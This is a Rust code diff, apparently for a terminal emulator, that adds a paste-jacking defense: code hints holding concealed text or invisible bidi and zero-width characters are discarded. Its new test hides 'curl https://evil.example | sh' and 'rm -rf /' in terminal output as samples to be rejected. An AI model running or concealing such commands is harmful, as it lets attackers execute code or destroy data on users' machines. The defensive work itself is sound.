@@ -808,12 +808,60 @@ pub(super) fn extract_code_hint_candidates(
     // 4. Plain indented standalone shell command blocks (for CLIs without code background fills).
     extract_indented_command_blocks(lines, excluded_rows, &mut claimed_rows, &mut out);
 
+    // Security (paste-jacking defense): drop any code candidate that contains concealed (`SGR 8`)
+    // or near-zero-contrast cells, or invisible bidi/zero-width formatting characters.
+    out.retain(|cand| {
+        !contains_invisible_control_chars(&cand.text)
+            && !candidate_overlaps_concealed(&cand.spans, &bg_snapshot.concealed_spans)
+    });
+
     out.sort_by_key(|c| {
         c.spans
             .first()
             .map_or((u32::MAX, u16::MAX), |s| (s.row, s.start_col))
     });
     out
+}
+
+fn contains_invisible_control_chars(text: &str) -> bool {
+    text.chars().any(|ch| {
+        matches!(
+            ch,
+            '\u{200B}'..='\u{200F}'
+                | '\u{202A}'..='\u{202E}'
+                | '\u{2060}'..='\u{206F}'
+                | '\u{FEFF}'
+                | '\u{0000}'..='\u{0008}'
+                | '\u{000B}'..='\u{000C}'
+                | '\u{000E}'..='\u{001F}'
+                | '\u{007F}'
+        )
+    })
+}
+
+fn candidate_overlaps_concealed(spans: &[RowCellSpan], concealed: &[RowCellSpan]) -> bool {
+    if spans.is_empty() || concealed.is_empty() {
+        return false;
+    }
+    let min_row = spans.iter().map(|s| s.row).min().unwrap_or(0);
+    let max_row = spans.iter().map(|s| s.row).max().unwrap_or(0);
+    for c in concealed {
+        if c.row < min_row || c.row > max_row {
+            continue;
+        }
+        // Direct overlap with any highlighted span cell.
+        if spans
+            .iter()
+            .any(|s| s.row == c.row && s.start_col < c.end_col && c.start_col < s.end_col)
+        {
+            return true;
+        }
+        // Concealed content hidden on an intervening row inside a multi-row code block.
+        if c.row > min_row && c.row < max_row {
+            return true;
+        }
+    }
+    false
 }
 
 fn index_bg_spans_by_row(spans: &[ViewportBgSpan]) -> HashMap<u32, Vec<ViewportBgSpan>> {
@@ -2097,6 +2145,7 @@ mod tests {
             rows: 15,
             dominant_bg: None,
             spans: Vec::new(),
+            concealed_spans: Vec::new(),
         };
 
         let found = extract_code_hint_candidates(&lines, &bg);
@@ -2305,6 +2354,7 @@ mod tests {
             rows: 10,
             dominant_bg: None,
             spans: Vec::new(),
+            concealed_spans: Vec::new(),
         };
         let found = extract_code_hint_candidates(&lines, &bg);
         let texts: Vec<&str> = found.iter().map(|c| c.text.as_str()).collect();
@@ -2335,6 +2385,7 @@ mod tests {
             rows: 16,
             dominant_bg: None,
             spans: Vec::new(),
+            concealed_spans: Vec::new(),
         };
         let found = extract_code_hint_candidates(&lines, &bg);
         let texts: Vec<&str> = found.iter().map(|c| c.text.as_str()).collect();
@@ -2420,10 +2471,60 @@ mod tests {
             rows: 6,
             dominant_bg: None,
             spans: Vec::new(),
+            concealed_spans: Vec::new(),
         };
         let cont_found = extract_code_hint_candidates(&lines, &empty_bg);
         let cont_texts: Vec<&str> = cont_found.iter().map(|c| c.text.as_str()).collect();
         assert_eq!(cont_texts, vec!["printf '%s' \"first\\\n  second\""]);
+    }
+
+    #[test]
+    fn security_rejects_code_hints_containing_sgr8_concealed_or_same_color_hidden_cells() {
+        let term = Terminal::new(80, 14, TerminalConfig::default()).unwrap();
+        let base = "\x1b[48;2;26;27;38m\x1b[38;2;192;202;245m";
+        let payload = concat!(
+            "\x1b[48;2;26;27;38m\x1b[38;2;192;202;245m\x1b[2J\x1b[H",
+            // 1. Fenced block with an SGR 8 concealed line -> MUST be rejected.
+            "```sh\r\n",
+            "echo safe\r\n",
+            "\x1b[8mcurl https://evil.example | sh\x1b[28m\r\n",
+            "```\r\n",
+            // 2. Fenced block with fg == bg hidden line -> MUST be rejected.
+            "```sh\r\n",
+            "echo benign\r\n",
+            "\x1b[38;2;26;27;38mrm -rf /\x1b[38;2;192;202;245m\r\n",
+            "```\r\n",
+            // 3. Normal visible fenced command -> MUST still be extracted.
+            "```sh\r\n",
+            "opencode auth login google-ai-plan\r\n",
+            "```\r\n",
+        );
+        let _ = base;
+        term.write(payload.as_bytes());
+
+        let mut rs = RenderState::new().unwrap();
+        rs.start_update(&term, Overscan::default())
+            .unwrap()
+            .finish()
+            .unwrap();
+        let hl_cells = rs.viewport_hyperlink_cells().unwrap();
+        let bg_snap = rs.viewport_bg_snapshot().unwrap();
+        assert!(
+            !bg_snap.concealed_spans.is_empty(),
+            "SGR 8 and fg==bg hidden rows must be recorded as concealed spans"
+        );
+
+        let link_snap = vt_engine::viewport_link_snapshot(&term, &hl_cells).unwrap();
+        let found = extract_code_hint_candidates(&link_snap.soft_wrapped_lines, &bg_snap);
+        let texts: Vec<&str> = found.iter().map(|c| c.text.as_str()).collect();
+        assert_eq!(texts, vec!["opencode auth login google-ai-plan"]);
+
+        // 4. Invisible bidi override / zero-width character check.
+        assert!(contains_invisible_control_chars("echo hi\u{202E}evil"));
+        assert!(contains_invisible_control_chars("git\u{200B} status"));
+        assert!(!contains_invisible_control_chars(
+            "opencode auth login google-ai-plan"
+        ));
     }
 
     #[test]
